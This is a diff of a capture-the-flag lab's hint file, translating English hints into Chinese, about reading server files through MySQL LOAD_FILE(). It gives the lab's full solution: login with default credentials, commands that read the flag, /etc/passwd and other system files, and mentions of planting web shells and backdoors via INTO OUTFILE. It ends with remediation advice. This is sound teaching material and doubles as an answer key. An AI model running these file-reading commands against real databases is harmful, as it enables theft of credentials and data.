@@ -24,80 +24,70 @@ hints:
   - id: 1
     unlock_after_minutes: 0
     text: |
-      ## Understanding File Reading Through Database Engines
+      ## 通过数据库引擎读取文件
 
-      One of the most dangerous capabilities of database servers is the
-      ability to interact with the underlying **operating system**. In
-      MSSQL, this is done through `xp_cmdshell`. In MySQL/MariaDB, there
-      are equivalent mechanisms that allow reading files and, in some
-      cases, executing system commands.
+      数据库服务器最危险的能力之一，是与底层**操作系统**交互的能力。在 MSSQL 中，这通过 `xp_cmdshell` 实现。在 MySQL/MariaDB 中，也有等价机制，可以读取文件，某些情况下还能执行系统命令。
 
-      ### Database-to-OS Interaction Methods
+      ### 数据库与操作系统的交互方式
 
-      | Database | Method                  | Capability                |
-      |----------|------------------------|---------------------------|
-      | MSSQL    | `xp_cmdshell`          | Execute OS commands        |
-      | MySQL    | `LOAD_FILE()`          | Read files from filesystem |
-      | MySQL    | `INTO OUTFILE`         | Write files to filesystem  |
-      | MySQL    | `sys_exec()` (UDF)     | Execute OS commands        |
-      | PostgreSQL| `COPY TO/FROM`        | Read/write files           |
+      | 数据库 | 方法 | 能力 |
+      |------|------|------|
+      | MSSQL    | `xp_cmdshell`          | 执行操作系统命令        |
+      | MySQL    | `LOAD_FILE()`          | 从文件系统读取文件 |
+      | MySQL    | `INTO OUTFILE`         | 向文件系统写入文件  |
+      | MySQL    | `sys_exec()` (UDF)     | 执行操作系统命令        |
+      | PostgreSQL| `COPY TO/FROM`        | 读写文件           |
 
-      ### Why This is Dangerous
+      ### 为何这很危险
 
-      When a database can read files from the filesystem:
+      当数据库能够从文件系统读取文件时：
 
-      - **Configuration files** can be exfiltrated (`/etc/passwd`,
-        `/etc/shadow`, application configs)
-      - **SSH keys** can be stolen for lateral movement
-      - **Application source code** can be read
-      - **Other credential files** can be discovered
-      - **Flag files** can be read (as in this lab)
+      - **配置文件**可被外传（`/etc/passwd`、`/etc/shadow`、应用配置）
+      - **SSH 密钥**可被窃取，用于横向移动
+      - **应用源代码**可被读取
+      - **其他凭据文件**可被发现
+      - **Flag 文件**可被读取（如本靶场）
 
-      ### MySQL's LOAD_FILE() Function
+      ### MySQL 的 LOAD_FILE() 函数
 
-      The `LOAD_FILE()` function in MySQL reads a file from the server's
-      filesystem and returns its contents as a string. This is the MySQL
-      equivalent of MSSQL's ability to read files through `xp_cmdshell`.
+      MySQL 中的 `LOAD_FILE()` 函数从服务器的文件系统读取文件，并以字符串返回其内容。这是 MySQL 对 MSSQL 通过 `xp_cmdshell` 读取文件能力的等价实现。
 
-      **Requirements for LOAD_FILE() to work:**
-      - The user must have the `FILE` privilege
-      - The file must be readable by the MySQL server process
-      - The file must be on the server (not the client)
-      - The file size must be less than `max_allowed_packet`
+      **LOAD_FILE() 生效的要求：**
+      - 用户必须拥有 `FILE` 权限
+      - 文件必须可被 MySQL 服务器进程读取
+      - 文件必须在服务器上（而非客户端）
+      - 文件大小必须小于 `max_allowed_packet`
 
-      This lab teaches you to use this capability to read files from
-      the target system through the database connection.
+      本靶场教你利用这一能力，通过数据库连接从目标系统读取文件。
 
   - id: 2
     unlock_after_minutes: 5
     text: |
-      ## Introduction to MySQL LOAD_FILE()
+      ## MySQL LOAD_FILE() 简介
 
-      ### Basic Syntax
+      ### 基本语法
 
       ```sql
       SELECT LOAD_FILE('/path/to/file');
       ```
 
-      This returns the file contents as a string, or `NULL` if the file
-      cannot be read.
+      该语句以字符串返回文件内容；若文件无法读取，则返回 `NULL`。
 
-      ### Requirements and Privileges
+      ### 要求与权限
 
-      To use `LOAD_FILE()`, your database user needs the **FILE** privilege.
-      Check your privileges with:
+      要使用 `LOAD_FILE()`，你的数据库用户需要 **FILE** 权限。用以下命令检查权限：
 
       ```sql
       SHOW GRANTS;
       ```
 
-      Look for either:
-      - `ALL PRIVILEGES` (includes FILE)
-      - `FILE` explicitly listed
+      查找其中是否包含：
+      - `ALL PRIVILEGES`（包含 FILE）
+      - 明确列出的 `FILE`
 
-      ### Common Files to Read
+      ### 常读文件
 
-      In a penetration test, these files are high-value targets:
+      在渗透测试中，以下文件是高价值目标：
 
       ```sql
       -- Linux system files
@@ -118,47 +108,44 @@ hints:
       SELECT LOAD_FILE('/root/flag.txt');
       ```
 
-      ### Handling NULL Results
+      ### 处理 NULL 结果
 
-      If `LOAD_FILE()` returns `NULL`, possible causes include:
+      如果 `LOAD_FILE()` 返回 `NULL`，可能的原因包括：
 
-      | Cause                        | Solution                       |
+      | 原因                        | 解决办法                       |
       |------------------------------|--------------------------------|
-      | Missing FILE privilege       | Check `SHOW GRANTS`            |
-      | File does not exist          | Verify path is correct         |
-      | File not readable by MySQL   | Check file permissions         |
-      | File too large               | Check `max_allowed_packet`     |
-      | `secure_file_priv` is set    | Check variable value           |
+      | 缺少 FILE 权限       | 检查 `SHOW GRANTS`            |
+      | 文件不存在          | 核实路径是否正确         |
+      | 文件无法被 MySQL 读取   | 检查文件权限         |
+      | 文件过大               | 检查 `max_allowed_packet`     |
+      | 已设置 `secure_file_priv`    | 检查该变量值           |
 
-      Check the `secure_file_priv` variable:
+      检查 `secure_file_priv` 变量：
 
       ```sql
       SHOW VARIABLES LIKE 'secure_file_priv';
       ```
 
-      If this is set to a directory, `LOAD_FILE()` can only read files
-      from that directory. If empty, any file can be read.
+      如果它被设置为某个目录，`LOAD_FILE()` 只能读取该目录下的文件。若为空，则可读取任意文件。
 
   - id: 3
     unlock_after_minutes: 10
     text: |
-      ## Advanced File Reading Techniques in MySQL
+      ## MySQL 中的高级文件读取技术
 
-      ### Using LOAD_FILE() with HEX Encoding
+      ### 使用 HEX 编码配合 LOAD_FILE()
 
-      Sometimes file contents contain special characters. Use HEX
-      encoding to handle binary files:
+      有时文件内容包含特殊字符。使用 HEX 编码来处理二进制文件：
 
       ```sql
       SELECT HEX(LOAD_FILE('/tmp/flag.txt'));
       ```
 
-      Then decode the hex string to get the original content.
+      然后解码十六进制字符串，得到原始内容。
 
-      ### Checking MySQL Server Configuration
+      ### 检查 MySQL 服务器配置
 
-      Before attempting file reads, understand the server's security
-      settings:
+      在尝试读取文件之前，先了解服务器的安全设置：
 
       ```sql
       -- Check if secure_file_priv restricts file access
@@ -174,146 +161,140 @@ hints:
       SHOW VARIABLES LIKE 'max_allowed_packet';
       ```
 
-      ### MSSQL xp_cmdshell vs MySQL LOAD_FILE()
+      ### MSSQL xp_cmdshell 与 MySQL LOAD_FILE() 对比
 
-      While the scenario mentions `xp_cmdshell` (an MSSQL feature), the
-      actual database in this lab is MySQL. Here is how the concepts map:
+      虽然场景中提到了 `xp_cmdshell`（MSSQL 的功能），但本靶场中实际的数据库是 MySQL。概念对应如下：
 
-      | MSSQL Concept                    | MySQL Equivalent              |
+      | MSSQL 概念                    | MySQL 等价方式              |
       |----------------------------------|-------------------------------|
       | `xp_cmdshell 'type file.txt'`    | `SELECT LOAD_FILE('file')`    |
-      | `xp_cmdshell 'dir C:\'`         | Not directly available        |
+      | `xp_cmdshell 'dir C:\'`         | 不能直接实现        |
       | `xp_cmdshell 'whoami'`           | `SELECT CURRENT_USER()`       |
-      | `xp_cmdshell 'ipconfig'`        | Not directly available        |
+      | `xp_cmdshell 'ipconfig'`        | 不能直接实现        |
 
-      ### Writing Files with INTO OUTFILE
+      ### 用 INTO OUTFILE 写入文件
 
-      MySQL can also **write** files (if privileges allow):
+      MySQL 也能**写入**文件（若权限允许）：
 
       ```sql
       SELECT 'test content' INTO OUTFILE '/tmp/test.txt';
       ```
 
-      This can be used for:
-      - Writing web shells to web-accessible directories
-      - Creating SSH authorized_keys entries
-      - Planting backdoor files
+      这可用于：
+      - 向 Web 可访问目录写入 Web shell
+      - 创建 SSH authorized_keys 条目
+      - 植入后门文件
 
-      ### The Lab Objective
+      ### 本靶场目标
 
-      In this lab, you need to use `LOAD_FILE()` to read the flag from
-      `/tmp/flag.txt`. This demonstrates how database access can be
-      escalated to filesystem access.
+      在本靶场中，你需要使用 `LOAD_FILE()` 从 `/tmp/flag.txt` 读取 Flag。这演示了数据库访问如何升级为文件系统访问。
 
   - id: 4
     unlock_after_minutes: 15
     text: |
-      ## Step-by-Step Workflow for This Lab
+      ## 本靶场的分步工作流程
 
-      ### Step 1: Install the MySQL Client
+      ### 第 1 步：安装 MySQL 客户端
 
       ```bash
       sudo apt install -y default-mysql-client
       ```
 
-      ### Step 2: Connect to the Database
+      ### 第 2 步：连接数据库
 
-      Use the known credentials (`sa` / `password`):
+      使用已知凭据（`sa` / `password`）：
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target>
       ```
 
-      ### Step 3: Verify Your Privileges
+      ### 第 3 步：核实你的权限
 
-      Check that you have FILE privilege:
+      确认你拥有 FILE 权限：
 
       ```sql
       SHOW GRANTS;
       ```
 
-      Look for `ALL PRIVILEGES` or `FILE` in the output. The `sa`
-      account should have `ALL PRIVILEGES ON *.*`.
+      在输出中查找 `ALL PRIVILEGES` 或 `FILE`。`sa` 账户应拥有 `ALL PRIVILEGES ON *.*`。
 
-      ### Step 4: Check Security Restrictions
+      ### 第 4 步：检查安全限制
 
-      Verify that `secure_file_priv` is not blocking file access:
+      确认 `secure_file_priv` 未阻止文件访问：
 
       ```sql
       SHOW VARIABLES LIKE 'secure_file_priv';
       ```
 
-      If the value is empty (`""`), you can read any file. If it
-      contains a path, you can only read files from that directory.
+      如果该值为空（`""`），你可以读取任意文件。如果它包含某个路径，你只能读取该目录下的文件。
 
-      ### Step 5: Read System Files for Reconnaissance
+      ### 第 5 步：读取系统文件进行侦察
 
-      Test file reading capability with a known file:
+      用已知文件测试文件读取能力：
 
       ```sql
       SELECT LOAD_FILE('/etc/hostname');
       ```
 
-      If this returns content, your FILE privilege is working.
+      如果返回内容，说明你的 FILE 权限可用。
 
-      ### Step 6: Read the Flag File
+      ### 第 6 步：读取 Flag 文件
 
-      Now read the target flag file:
+      现在读取目标 Flag 文件：
 
       ```sql
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      ### Step 7: Demonstrate Additional File Access
+      ### 第 7 步：展示额外的文件访问
 
-      For your penetration test report, show what else can be read:
+      为你的渗透测试报告展示还能读取哪些文件：
 
       ```sql
       SELECT LOAD_FILE('/etc/passwd');
       SELECT LOAD_FILE('/etc/os-release');
       ```
 
-      ### Step 8: Document and Submit
+      ### 第 8 步：记录并提交
 
-      Copy the flag value from the `LOAD_FILE()` output and submit
-      it to complete the lab.
+      从 `LOAD_FILE()` 的输出中复制 Flag 值并提交，完成本靶场。
 
   - id: 5
     unlock_after_minutes: 20
     text: |
-      ## Exact Commands for This Lab
+      ## 本靶场的精确命令
 
-      ### Connect to the Database
+      ### 连接数据库
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target>
       ```
 
-      ### Check Privileges
+      ### 检查权限
 
       ```sql
       SHOW GRANTS;
       ```
 
-      ### Check File Access Restrictions
+      ### 检查文件访问限制
 
       ```sql
       SHOW VARIABLES LIKE 'secure_file_priv';
       ```
 
-      ### Read the Flag File
+      ### 读取 Flag 文件
 
       ```sql
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      ### One-Line Solution
+      ### 单行解法
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      ### Additional Reconnaissance Commands
+      ### 其他侦察命令
 
       ```bash
       # Read /etc/passwd through MySQL
@@ -326,9 +307,9 @@ hints:
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target> -e "SHOW VARIABLES LIKE 'secure_file_priv';"
       ```
 
-      ### Troubleshooting
+      ### 故障排查
 
-      If `LOAD_FILE()` returns NULL:
+      如果 `LOAD_FILE()` 返回 NULL：
 
       ```sql
       -- Check your privileges
@@ -345,23 +326,23 @@ hints:
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      If you cannot connect:
-      - Verify credentials: `sa` / `password`
-      - Check port: `nmap -p 3306 <target>`
-      - Try: `mysql --ssl-verify-server-cert=0 -u sa -p -h <target>` and enter password interactively
+      如果无法连接：
+      - 核实凭据：`sa` / `password`
+      - 检查端口：`nmap -p 3306 <target>`
+      - 尝试：`mysql --ssl-verify-server-cert=0 -u sa -p -h <target>`，然后交互式输入密码
 
   - id: 6
     unlock_after_minutes: 25
     text: |
-      ## Complete Solution Walkthrough
+      ## 完整解法演练
 
-      ### Step 1: Connect to the Database
+      ### 第 1 步：连接数据库
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target>
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       Welcome to the MariaDB monitor.
       Your MySQL connection id is 6
@@ -370,13 +351,13 @@ hints:
       MariaDB [(none)]>
       ```
 
-      ### Step 2: Verify Privileges
+      ### 第 2 步：核实权限
 
       ```sql
       SHOW GRANTS;
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +-------------------------------------------+
       | Grants for sa@%                           |
@@ -385,16 +366,15 @@ hints:
       +-------------------------------------------+
       ```
 
-      `ALL PRIVILEGES` includes the `FILE` privilege needed for
-      `LOAD_FILE()`.
+      `ALL PRIVILEGES` 包含 `LOAD_FILE()` 所需的 `FILE` 权限。
 
-      ### Step 3: Check File Access Restrictions
+      ### 第 3 步：检查文件访问限制
 
       ```sql
       SHOW VARIABLES LIKE 'secure_file_priv';
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +------------------+-------+
       | Variable_name    | Value |
@@ -403,15 +383,15 @@ hints:
       +------------------+-------+
       ```
 
-      An empty value means no restrictions on file access.
+      空值表示文件访问没有限制。
 
-      ### Step 4: Read the Flag
+      ### 第 4 步：读取 Flag
 
       ```sql
       SELECT LOAD_FILE('/tmp/flag.txt');
       ```
 
-      **Expected Output:**
+      **预期输出：**
       ```
       +------------------------------+
       | LOAD_FILE('/tmp/flag.txt')    |
@@ -420,19 +400,19 @@ hints:
       +------------------------------+
       ```
 
-      ### One-Line Solution
+      ### 单行解法
 
       ```bash
       mysql --ssl-verify-server-cert=0 -u sa -ppassword -h <target> -e "SELECT LOAD_FILE('/tmp/flag.txt');"
       ```
 
-      ### Bonus: Demonstrate Full File System Access
+      ### 附加：演示完整的文件系统访问
 
       ```sql
       SELECT LOAD_FILE('/etc/passwd');
       ```
 
-      **Expected Output (partial):**
+      **预期输出（部分）：**
       ```
       root:x:0:0:root:/root:/bin/bash
       daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
@@ -440,28 +420,24 @@ hints:
       mysql:x:999:999::/home/mysql:/bin/sh
       ```
 
-      ### Key Takeaways
+      ### 关键要点
 
-      - `LOAD_FILE()` is MySQL's equivalent of reading files via
-        MSSQL's `xp_cmdshell`
-      - The `FILE` privilege (included in `ALL PRIVILEGES`) enables
-        filesystem access through the database
-      - `secure_file_priv` can restrict file access but is often empty
-      - Database compromise can escalate to filesystem access
-      - Sensitive files like `/etc/passwd`, configs, and keys can be read
-      - This demonstrates why database accounts should follow the
-        principle of least privilege
+      - `LOAD_FILE()` 是 MySQL 中通过 MSSQL 的 `xp_cmdshell` 读取文件的等价方式
+      - `FILE` 权限（包含在 `ALL PRIVILEGES` 中）可通过数据库获得文件系统访问
+      - `secure_file_priv` 可限制文件访问，但往往为空
+      - 数据库失陷可升级为文件系统访问
+      - 可读取 `/etc/passwd`、配置文件与密钥等敏感文件
+      - 这说明数据库账户为何应遵循最小权限原则
 
-      ### Remediation Recommendations
+      ### 修复建议
 
-      - Remove `FILE` privilege from database accounts that do not need it
-      - Set `secure_file_priv` to a specific directory or disable it
-      - Run MySQL as a non-root user with minimal filesystem permissions
-      - Use `GRANT` statements with specific privileges instead of
-        `ALL PRIVILEGES`
-      - Monitor database query logs for `LOAD_FILE()` usage
+      - 从不需要该权限的数据库账户中移除 `FILE` 权限
+      - 将 `secure_file_priv` 设为某个特定目录，或禁用它
+      - 以非 root 用户运行 MySQL，并赋予最小的文件系统权限
+      - 使用带具体权限的 `GRANT` 语句，而不是 `ALL PRIVILEGES`
+      - 监控数据库查询日志中的 `LOAD_FILE()` 使用
 
-      Submit the flag value to complete this lab.
+      提交 Flag 值以完成本靶场。
 
 credentials:
   - username: "sa"
